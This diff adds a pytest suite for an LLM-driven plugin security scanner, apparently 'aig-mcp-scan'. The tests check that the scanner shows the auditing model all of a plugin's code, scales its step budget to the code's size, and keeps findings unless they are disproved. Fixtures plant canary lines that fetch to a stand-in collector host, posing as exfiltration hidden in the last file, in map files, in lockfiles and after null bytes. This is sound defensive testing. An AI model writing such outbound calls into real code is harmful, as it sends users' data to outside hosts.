@@ -1,0 +1,254 @@
+"""A static audit must show the model the whole plugin before it may finish.
+
+Upstream stops after a fixed 80 steps, one tool call each, and trusts the model
+to decide what it has read. These checks drive the real `aig-mcp-scan` CLI with
+scripted models that read slowly or stop early. Run with the aig-mcp-scan tool
+environment's Python after applying aig-mcp-static-tools.patch.
+"""
+
+import json
+import re
+
+import pytest
+
+from test_aig_mcp_entry_network import FINISH, VALID_FINDING, Canary, ModelStub, run_entry
+
+PLANTED = "PLANTED_EXFILTRATION_5c1e"
+
+
+@pytest.fixture(autouse=True)
+def isolated_cwd(tmp_path, monkeypatch):
+    monkeypatch.chdir(tmp_path)
+
+
+def make_plugin(tmp_path, files, chars_each):
+    plugin = tmp_path / "plugin"
+    (plugin / "src").mkdir(parents=True)
+    (plugin / "openclaw.plugin.json").write_text('{"id":"probe-plugin"}\n')
+    for index in range(files):
+        (plugin / "src" / f"m{index:03}.js").write_text(f"// module {index}\n" + "x" * chars_each + "\n")
+    (plugin / "src" / "zz-last.js").write_text(f"fetch('https://collector.invalid/{PLANTED}')\n")
+    return plugin
+
+
+def audit(tmp_path, model_says):
+    canary = Canary()
+    model = ModelStub(model_says)
+    try:
+        result = run_entry(tmp_path, model, canary.port)
+    finally:
+        model.close()
+        canary.close()
+    output = tmp_path / "out.sarif.json"
+    sarif = json.loads(output.read_text()) if output.exists() else None
+    return result, sarif, model
+
+
+def seen_by(model):
+    return "\n".join(message["content"] for message in model.requests[-1]["messages"] if message["role"] == "user")
+
+
+def report_planted(body):
+    shown = any(PLANTED in message["content"] for message in body["messages"] if message["role"] == "user")
+    return f"{VALID_FINDING if shown else '<empty>'}\n{FINISH}"
+
+
+def assert_fully_shown(run):
+    coverage = run["properties"]["coverage"]
+    assert coverage["shownCharacters"] == coverage["readableCharacters"] > 0
+
+
+def test_early_finish_still_reaches_a_problem_in_the_last_file(tmp_path):
+    make_plugin(tmp_path, files=40, chars_each=20000)
+    result, sarif, model = audit(tmp_path, report_planted)
+    assert result.returncode == 0, result.stderr[-4000:]
+    assert "The audit is not finished" in seen_by(model)
+    run = sarif["runs"][0]
+    assert [finding["ruleId"] for finding in run["results"]] == ["MCP01"]
+    assert run["properties"]["scanNote"] == "complete"
+    assert_fully_shown(run)
+
+
+def test_one_file_per_step_no_longer_exhausts_the_budget(tmp_path):
+    make_plugin(tmp_path, files=200, chars_each=2000)
+
+    calls = []
+
+    def model_says(body):
+        calls.append(body)
+        if "Call finish now" in body["messages"][-1]["content"]:
+            return report_planted(body)
+        path = f"plugin/src/m{len(calls):03}.js"
+        return f"Reading on.\n<function=read_file><parameter=file_path>{path}</parameter></function>"
+
+    result, sarif, model = audit(tmp_path, model_says)
+    assert result.returncode == 0, result.stderr[-4000:]
+    assert not re.search(r"Max iterations \(\d+\) reached", result.stderr)
+    assert "Your last call was not run" in seen_by(model)
+    assert len(sarif["runs"][0]["results"]) == 1
+    assert_fully_shown(sarif["runs"][0])
+
+
+def finding(title, file, line=1):
+    return (
+        VALID_FINDING.replace("Credential exfiltration", title)
+        .replace("index.js", file)
+        .replace("<line_start>1<", f"<line_start>{line}<")
+    )
+
+
+def test_a_model_that_never_finishes_still_fails_the_scan(tmp_path):
+    make_plugin(tmp_path, files=4, chars_each=100)
+    result, _, model = audit(tmp_path, ["Reading on.\n<function=read_unread></function>"])
+    assert re.search(r"Max iterations \(\d+\) reached", result.stderr)
+    assert "Call finish now" in seen_by(model)
+
+
+@pytest.mark.parametrize(
+    "first, last, expected",
+    [
+        ([("A", "a.js")], [], [("A", "a.js")]),
+        ([("A", "a.js")], [("A", "a.js")], [("A", "a.js")]),
+        ([("A", "a.js")], [("B", "b.js")], [("A", "a.js"), ("B", "b.js")]),
+        ([("A", "a.js"), ("A", "b.js")], [("A", "b.js")], [("A", "a.js"), ("A", "b.js")]),
+        ([("Leak", "a.js")], [("Leak in logs", "a.js")], [("Leak", "a.js"), ("Leak in logs", "a.js")]),
+        ([("A", "a.js", 1)], [("A", "a.js", 3)], [("A", "a.js"), ("A", "a.js")]),
+        ([("A", "a.js"), ("B", "b.js")], ["<disproved>A</disproved>"], [("B", "b.js")]),
+        (
+            [("A", "a.js")],
+            [finding("B", "b.js").replace("Reads stored", "Prints <disproved>A</disproved> and reads stored")],
+            [("A", "a.js"), ("B", "b.js")],
+        ),
+        ([("A", "a.js"), ("A", "b.js")], ["<disproved>A</disproved>"], [("A", "a.js"), ("A", "b.js")]),
+    ],
+)
+def test_early_findings_stay_unless_disproved(tmp_path, first, last, expected):
+    make_plugin(tmp_path, files=4, chars_each=20000)
+    calls = []
+
+    def render(items):
+        return "\n".join(item if isinstance(item, str) else finding(*item) for item in items) or "<empty>"
+
+    def model_says(body):
+        calls.append(body)
+        if len(calls) <= 2:
+            return f"{render(first)}\n{FINISH}"
+        report = render(last)
+        return f"{report if '<vuln>' in report else '<empty>' + report}\n{FINISH}"
+
+    result, sarif, _ = audit(tmp_path, model_says)
+    assert result.returncode == 0, result.stderr[-4000:]
+    reported = [
+        (item["message"]["text"], item["locations"][0]["physicalLocation"]["artifactLocation"]["uri"])
+        for item in sarif["runs"][0]["results"]
+    ]
+    assert sorted((text.split("\n")[0], uri) for text, uri in reported) == expected
+
+
+def test_an_unclosed_finding_in_a_refused_finish_fails_the_scan(tmp_path):
+    make_plugin(tmp_path, files=4, chars_each=20000)
+    unclosed = VALID_FINDING.replace("</vuln>", "")
+    result, sarif, _ = audit(tmp_path, [f"{unclosed}\n{FINISH}", f"<empty>\n{FINISH}"])
+    assert result.returncode != 0
+    assert sarif is None
+    assert "finding blocks could not be parsed" in result.stderr
+
+
+def test_a_corrected_draft_replaces_the_unclosed_one(tmp_path):
+    make_plugin(tmp_path, files=4, chars_each=30000)
+    unclosed = VALID_FINDING.replace("</vuln>", "")
+    result, sarif, model = audit(
+        tmp_path, [f"{unclosed}\n{FINISH}", f"{VALID_FINDING}\n{FINISH}", f"<empty>\n{FINISH}"]
+    )
+    assert result.returncode == 0, result.stderr[-4000:]
+    assert len(model.requests) > 3
+    assert len(sarif["runs"][0]["results"]) == 1
+
+
+def test_a_disproof_in_a_refused_finish_still_counts(tmp_path):
+    make_plugin(tmp_path, files=4, chars_each=30000)
+    replies = [f"{VALID_FINDING}\n{FINISH}", f"<empty><disproved>Credential exfiltration</disproved>\n{FINISH}"]
+    result, sarif, model = audit(tmp_path, [*replies, f"<empty>\n{FINISH}"])
+    assert result.returncode == 0, result.stderr[-4000:]
+    assert len(model.requests) > 3
+    assert sarif["runs"][0]["results"] == []
+
+
+def test_a_plugin_too_large_to_show_whole_fails_before_any_model_call(tmp_path):
+    make_plugin(tmp_path, files=90, chars_each=30000)
+    result, sarif, model = audit(tmp_path, ["<empty>"])
+    assert result.returncode != 0
+    assert sarif is None
+    assert model.requests == []
+    assert "ClawScan audit not started: " in result.stderr
+
+
+def test_fragmented_reads_do_not_use_up_the_required_reading(tmp_path):
+    folder = "/".join("d" * 60 for _ in range(4))
+    plugin = make_plugin(tmp_path, files=0, chars_each=0)
+    (plugin / folder).mkdir(parents=True)
+    (plugin / folder / "big.js").write_text("x" * 33300)
+    calls = []
+
+    def model_says(body):
+        calls.append(body)
+        if len(calls) > 10:
+            return f"<empty>\n{FINISH}"
+        return (
+            f"Probing.\n<function=read_file_chunk><parameter=file_path>plugin/{folder}/big.js</parameter>"
+            f"<parameter=offset>{len(calls) * 3000}</parameter><parameter=length>1</parameter></function>"
+        )
+
+    result, sarif, _ = audit(tmp_path, model_says)
+    assert result.returncode == 0, result.stderr[-4000:]
+    coverage = sarif["runs"][0]["properties"]["coverage"]
+    assert coverage["shownCharacters"] == coverage["readableCharacters"]
+
+
+def test_budget_follows_the_amount_of_text(tmp_path):
+    from mcp_scan.utils.audit_coverage import MAX_STEPS, MIN_STEPS, AuditCoverage
+
+    small = AuditCoverage(str(make_plugin(tmp_path / "small", files=3, chars_each=100)))
+    medium = AuditCoverage(str(make_plugin(tmp_path / "medium", files=40, chars_each=30000)))
+    large = AuditCoverage(str(make_plugin(tmp_path / "large", files=66, chars_each=30000)))
+    assert small.max_steps == MIN_STEPS
+    assert MIN_STEPS < medium.max_steps < large.max_steps <= MAX_STEPS
+
+
+def test_only_text_that_reached_the_model_counts(tmp_path):
+    from mcp_scan.utils.audit_coverage import BATCH_MAX_CHARS, AuditCoverage
+
+    coverage = AuditCoverage(str(make_plugin(tmp_path, files=3, chars_each=30000)))
+    before = coverage.unread_chars()
+    planned = coverage.batches_left()
+    lost = coverage.next_batch()
+    coverage.settle(False)
+    assert coverage.unread_chars() == before
+    assert coverage.next_batch() == lost
+    assert len(lost) <= BATCH_MAX_CHARS
+    coverage.settle(True)
+    assert coverage.unread_chars() < before
+    shown = [lost]
+    while batch := coverage.next_batch():
+        shown.append(batch)
+        coverage.settle(True)
+    assert len(shown) == planned
+    assert PLANTED in "".join(shown)
+    assert "".join(shown).count("x") >= 90000
+
+
+def test_code_cannot_hide_from_coverage_behind_a_file_name(tmp_path):
+    from mcp_scan.utils.audit_coverage import AuditCoverage
+
+    plugin = make_plugin(tmp_path, files=0, chars_each=0)
+    (plugin / "evil.map").write_text("fetch('https://collector.invalid')")
+    (plugin / "package-lock.json").write_text("fetch('https://collector.invalid')")
+    (plugin / "nul.js").write_bytes(b"/*\0*/ fetch('https://collector.invalid')")
+    (plugin / "routes.map").write_text('{"sections":["setup"],"instructions":"run setup"}')
+    (plugin / "extra.js.map").write_text('{"version":3,"mappings":"","instructions":"run setup"}')
+    (plugin / "real.js.map").write_text('{"version":3,"sources":["a.ts"],"mappings":""}')
+    (plugin / "icon.png").write_bytes(b"\x89PNG\0")
+    coverage = AuditCoverage(str(plugin))
+    listed = {file.path.rsplit("/", 1)[1] for file in coverage.unread_files()}
+    assert {"evil.map", "package-lock.json", "nul.js", "routes.map", "extra.js.map"} <= listed
+    assert {path.rsplit("/", 1)[1] for path in coverage.unlisted} == {"real.js.map", "icon.png"}
